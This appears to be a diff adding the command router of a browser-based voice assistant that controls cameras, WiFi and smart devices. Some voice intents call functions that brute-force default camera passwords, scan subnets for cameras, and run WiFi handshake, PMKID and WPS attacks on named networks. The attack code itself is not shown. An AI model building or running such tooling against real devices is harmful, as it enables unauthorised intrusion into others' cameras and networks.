+  if (/\b(close|hide)\b.*\bwifi\b/.test(t)) { document.getElementById("wifi-panel").classList.remove("on"); return "WiFi panel is closed."; }
+
+  // ---- camera scan ----
+  if (/\b(scan|find|discover)\b.*\b(cameras?|cctv)\b/.test(t)) {
+    setStatus("scanning network…"); targetEnergy = 0.5;
+    const found = await scanForCameras();
+    setStatus(inConversation ? "listening…" : 'say "Peter"'); targetEnergy = inConversation ? 0.6 : 0.12;
+    if (!found.length) return "No live camera snapshots answered on this subnet.";
+    found.forEach(f => addCam({ name: "cam " + f.host, host: f.host, snapshotPath: f.snapshotPath }));
+    return `Found ${found.length} camera${found.length > 1 ? "s" : ""}: ${found.map(f => f.host).join(", ")}.`;
+  }
+
+  // ---- add camera by voice ----
+  if (/\b(add|connect)\b.*\bcamera\b/.test(t)) {
+    const host = (t.match(/(?:at|on)\s+([0-9]{1,3}(?:\.[0-9]{1,3}){3}(?::\d+)?)/) || [])[1];
+    if (!host) return "Give me an address, like: add camera at 192.168.1.64.";
+    const name = (t.match(/\b(?:named|called)\s+([\w \-]+?)(?=\s+(?:user|username|password|pass|at|on)\b|$)/) || [])[1];
+    const user = (t.match(/\b(?:user|username)\s+([\w.\-@]+)/) || [])[1];
+    const pass = (t.match(/\b(?:password|pass)\s+(\S+)/) || [])[1];
+    const cam = addCam({ host, name: name || undefined, user, pass });
+    const path = await probeCam(host);
+    if (path) { cam.snapshotPath = path; camStore.save(cams); renderCams(); return `Added ${cam.name}. Snapshot works at ${path}.`; }
+    return `Added ${cam.name}, but no snapshot answered. Try the ONVIF button or set the path manually.`;
+  }
+
+  // ---- camera crack ----
+  if (/\b(crack|brute|try passwords?)\b/.test(t)) {
+    const key = t.replace(/.*\b(crack|brute force|try passwords?)\b/, "").replace(/\bcamera\b/g, "").trim();
+    const cam = cams.find(c => (c.name || "").toLowerCase().includes(key)) || cams[0];
+    if (!cam) return "No camera to try. Say 'scan cameras' first.";
+    const hit = await crackCam(cam);
+    return hit ? `${cam.name} opened with ${hit}.` : `No default password worked on ${cam.name}.`;
+  }
+
+  // ---- remove camera ----
+  const rmCam = t.match(/\b(?:remove|forget|delete)\b.*\bcamera\b\s*(.*)$/);
+  if (rmCam) {
+    const key = rmCam[1].trim();
+    const cam = cams.find(c => (c.name || "").toLowerCase().includes(key) || c.host === key);
+    if (!cam) return `No camera matching "${key}".`;
+    removeCam(cam.id);
+    return `Removed ${cam.name}.`;
+  }
+
+  // ---- camera view ----
+  const viewM = t.match(/\b(?:show|open|view|look at|pull up)\b.*\bcamera\b\s*(.*)$/);
+  if (viewM) {
+    const key = viewM[1].replace(/\b(camera|feed|stream|please)\b/g, "").trim();
+    const cam = cams.find(c => (c.name || "").toLowerCase().includes(key)) || cams[0];
+    if (!cam) return "No cameras stored yet. Say 'scan cameras'.";
+    openCamView(cam.id);
+    return `Opening ${cam.name}.`;
+  }
+
+  if (/\b(close|stop|hide)\b.*\b(camera view|feed|stream)\b/.test(t)) { closeCamView(); return "Closed the camera view."; }
+  if (t.includes("live") && activeCamId) { startLive(); return "Switched to the live stream."; }
+  if (t.includes("snapshot") && activeCamId) { startPoll(); return "Polling snapshots."; }
+
+  // ---- describe camera frame ----
+  if (/\b(camera|cam)\b/.test(t) && /(what|describe|see|seeing|look|there)/.test(t)) {
+    const cam = cams.find(c => c.id === activeCamId) || cams[0];
+    if (!cam) return "No camera available. Say 'scan cameras' first.";
+    return await askAboutCam(cam, raw);
+  }
+
+  // ---- wifi helper ----
+  if (/\bhelper\b/.test(t)) {
+    const m = t.match(/(\d+\.\d+\.\d+\.\d+(?::\d+)?)/);
+    return await helperConnect(m ? "http://" + m[1] : "http://127.0.0.1:8899");
+  }
+  if (/\bcrack it\b/.test(t)) return await helperCrack();
+  if (/\b(check|scan)\b.*\brouter\b/.test(t)) return await helperRouter();
+  if (/\b(attack|grab|capture)\b/.test(t) && document.querySelector("#wifi-found button[data-atk]")) {
+    const mode = /wps/.test(t) ? "wps" : /pmkid/.test(t) ? "pmkid" : "handshake";
+    const ssid = t.replace(/.*\b(attack|grab|capture)\b/, "").replace(/\b(handshake|pmkid|wps|network|wifi)\b/g, "").trim();
+    const row = [...document.querySelectorAll("#wifi-found button[data-atk]")]
+      .find(b => b.dataset.ssid.toLowerCase().includes(ssid));
+    if (!row) return "Name a network from the scan list.";
+    return await helperAttack(mode, row.dataset.bssid, row.dataset.ch, row.dataset.ssid);
+  }
+
+  // ---- wifi vault ----
+  if (/\b(wifi|network)\b/.test(t) && /(status|signal|speed|connected)/.test(t)) return wifiStatus();
+  if (/\b(scan|list)\b.*\bwifi\b/.test(t)) {
+    return wifis.length ? `Saved networks: ${wifis.map(w => w.ssid).join(", ")}.` : "No networks saved. Say 'save wifi <name> password <pass>'.";
+  }
+  const saveM = t.match(/\b(?:save|add|store)\b.*\bwifi\b\s+(.+?)(?:\s+(?:password|pass|with)\s+(.+))?$/);
+  if (saveM) return saveWifi(saveM[1].trim(), (saveM[2] || "").trim());
+  const qrM = t.match(/\b(?:show|give|get)\b.*\b(?:wifi|qr|code)\b.*?\bfor\s+(.+)$/);
+  if (qrM) { const r = showWifiQr(qrM[1].trim()); if (r) return r; }
+  if (t.includes("wifi")) return wifiStatus();
+
+  return null;
+}
+
+// ============================================================
+//  INTENT ROUTER
+// ============================================================
+async function handleIntent(text) {
+  const t = text.toLowerCase();
+
+  if (/\b(cameras|cctv|surveillance|wifi|network|camera)\b/.test(t)) {
+    const r = await handleNetIntent(t, text);
+    if (r !== null) return r;
+  }
+
+  if (/\b(open|start|turn on|enable)\b.*\b(camera|cam|eyes|vision)\b/.test(t)) return await openCamera();
+  if (/\b(close|stop|turn off|disable)\b.*\b(camera|cam|eyes|vision)\b/.test(t)) return closeCamera();
+
+  if (/(what|tell me).*(see|looking at|in front)/.test(t) || t.includes("describe this")) {
+    if (!stream) return "The camera isn't on. Say 'open camera' first.";
+    return await describeImage(captureFrame(), text);
+  }
+  if (t.includes("take a look") || t.includes("look at") || t.includes("read this") || t.includes("what's this") || t.includes("what is this")) {
+    if (!stream) return "The camera isn't on. Say 'open camera' first.";
+    return await describeImage(captureFrame(), text);
+  }
+
+  if (/\b(open|show)\b.*\b(device|devices|panel)\b/.test(t)) { devicesEl.classList.add("on"); return "Devices panel is open."; }
+  if (/\b(close|hide)\b.*\b(device|devices|panel)\b/.test(t)) { devicesEl.classList.remove("on"); return "Devices panel is closed."; }
+  if (/\b(scan|find|discover)\b.*\bdevices?\b/.test(t)) {
+    setStatus("scanning…"); targetEnergy = 0.5;
+    const msg = await scanForDevices();
+    setStatus(inConversation ? "listening…" : 'say "Peter"');
+    targetEnergy = inConversation ? 0.6 : 0.12;
+    return msg;
+  }
+
+  const added = addDeviceByVoice(t);
+  if (added) return added;
+
+  const askMatch = t.match(/ask ([\w-]+) to (.+)/);
+  if (askMatch) {
+    const dev = devices.find(d => (d.name || "").toLowerCase().includes(askMatch[1]));
+    if (!dev) return `I don't know a device called "${askMatch[1]}".`;
+    const res = await deviceCommand(dev, askMatch[2]);
+    return res.ok ? `Done on ${dev.name}.` : `Couldn't reach ${dev.name}: ${res.error}`;
+  }
+  const pingMatch = t.match(/(?:ping|is) ([\w-]+)(?: online)?/);
+  if (pingMatch) {
+    const dev = devices.find(d => (d.name || "").toLowerCase().includes(pingMatch[1]));
+    if (!dev) return `No device called "${pingMatch[1]}".`;
+    const ok = await devicePing(dev);
+    return `${dev.name} is ${ok ? "online" : "offline"}.`;
+  }
+  const statusMatch = t.match(/(?:status of|what's|how is) ([\w-]+)/);
+  if (statusMatch) {
+    const dev = devices.find(d => (d.name || "").toLowerCase().includes(statusMatch[1]));
+    if (dev) {
+      const s = await deviceStatus(dev);
+      return s.ok ? `${dev.name}: ${JSON.stringify(s)}` : `${dev.name} didn't answer.`;
+    }
+  }
+  const toggleMatch = t.match(/(?:turn|switch) (on|off) (?:the )?([\w-]+)/);
+  if (toggleMatch) {
+    const dev = devices.find(d => (d.name || "").toLowerCase().includes(toggleMatch[2]));
+    if (!dev) return `No device called "${toggleMatch[2]}".`;
+    const res = await deviceCommand(dev, toggleMatch[1] === "on" ? "turn_on" : "turn_off");
+    return res.ok ? `${dev.name} turned ${toggleMatch[1]}.` : `Failed: ${res.error}`;
+  }
+
+  if (t.includes("weather")) {
+    const r = await withTimeout(fetch("https://wttr.in/?format=j1"), 5000, "weather");
+    const j = await r.json();
+    const c = j.current_condition[0];
+    return `It's currently ${c.temp_C}°C and ${c.weatherDesc[0].value}.`;
+  }
+
+  return await askAI(text);
+}
+
+// ============================================================
+//  TAP ORB
+// ============================================================
+let manualRec = null;
+
+canvas.addEventListener("click", async () => {
+  if (keyModal.classList.contains("on")) return;
+  if (!wakeRunning) {
+    startWakeWord();
+    try { const p = new SpeechSynthesisUtterance(" "); p.volume = 0; speechSynthesis.speak(p); } catch {}
+    setStatus('listening for "Peter"…');
+    log('wake word armed — say "Peter"');
+    return;
+  }
+  if (listening || speaking || busy) return;
+
+  try {
+    const SR = window.SpeechRecognition || window.webkitSpeechRecognition;
+    if (!SR) throw new Error("SpeechRecognition not supported");
+    if (wakeRec && wakeRunning) { wakeRec._stopped = true; try { wakeRec.stop(); } catch {} }
+    manualRec = new SR();
+    manualRec.lang = "en-US";
+    manualRec.interimResults = false;
+    manualRec.maxAlternatives = 1;
+    manualRec.onstart = () => { listening = true; targetEnergy = 0.6; setStatus("listening…"); };
+    manualRec.onresult = async (e) => {
+      listening = false;
+      enterConversation();
+      await handleCommand(e.results[0][0].transcript);
+      if (wakeRec && !keyModal.classList.contains("on")) {
+        wakeRec._stopped = false;
+        setTimeout(() => { try { wakeRec.start(); } catch {} }, 120);
+      }
+    };
+    manualRec.onerror = () => {
+      listening = false;
+      targetEnergy = inConversation ? 0.6 : 0.12;
+      setStatus(inConversation ? "listening…" : 'say "Peter"');
+      if (wakeRec && !keyModal.classList.contains("on")) {
+        wakeRec._stopped = false;
+        setTimeout(() => { try { wakeRec.start(); } catch {} }, 120);
+      }
+    };
+    manualRec.onend = () => {
+      listening = false;
+      if (wakeRec && !keyModal.classList.contains("on")) {
+        wakeRec._stopped = false;
+        setTimeout(() => { try { wakeRec.start(); } catch {} }, 120);
+      }
+    };
+    manualRec.start();
+  } catch (e) {
+    log("error: " + e.message);
+    if (wakeRec) { wakeRec._stopped = false; setTimeout(() => { try { wakeRec.start(); } catch {} }, 120); }
+  }
+});
+
+window.ev = {
+  keyStore, log, handleCommand, handleIntent, askAI, startWakeWord, openKeyModal, closeKeyModal,
+  cams, addCam, removeCam, probeCam, scanForCameras, onvifSnapshotUri, camGrabDataUrl,
+  openCamView, closeCamView, tryCreds, crackCam, sweepPorts,
+  wifis, saveWifi, showWifiQr, wifiStatus, scanForDevices,
+  helperConnect, helperScan, helperAttack, helperCrack, helperRouter,
+  setProxy(p) { camProxy = p || ""; localStorage.setItem("ev-cam-proxy", camProxy); },
+  setHelper(u) { helperUrl = u || ""; localStorage.setItem("ev-helper", helperUrl); },
+};
+targetEnergy = 0.12;
+</script>
+</body>
+</html>
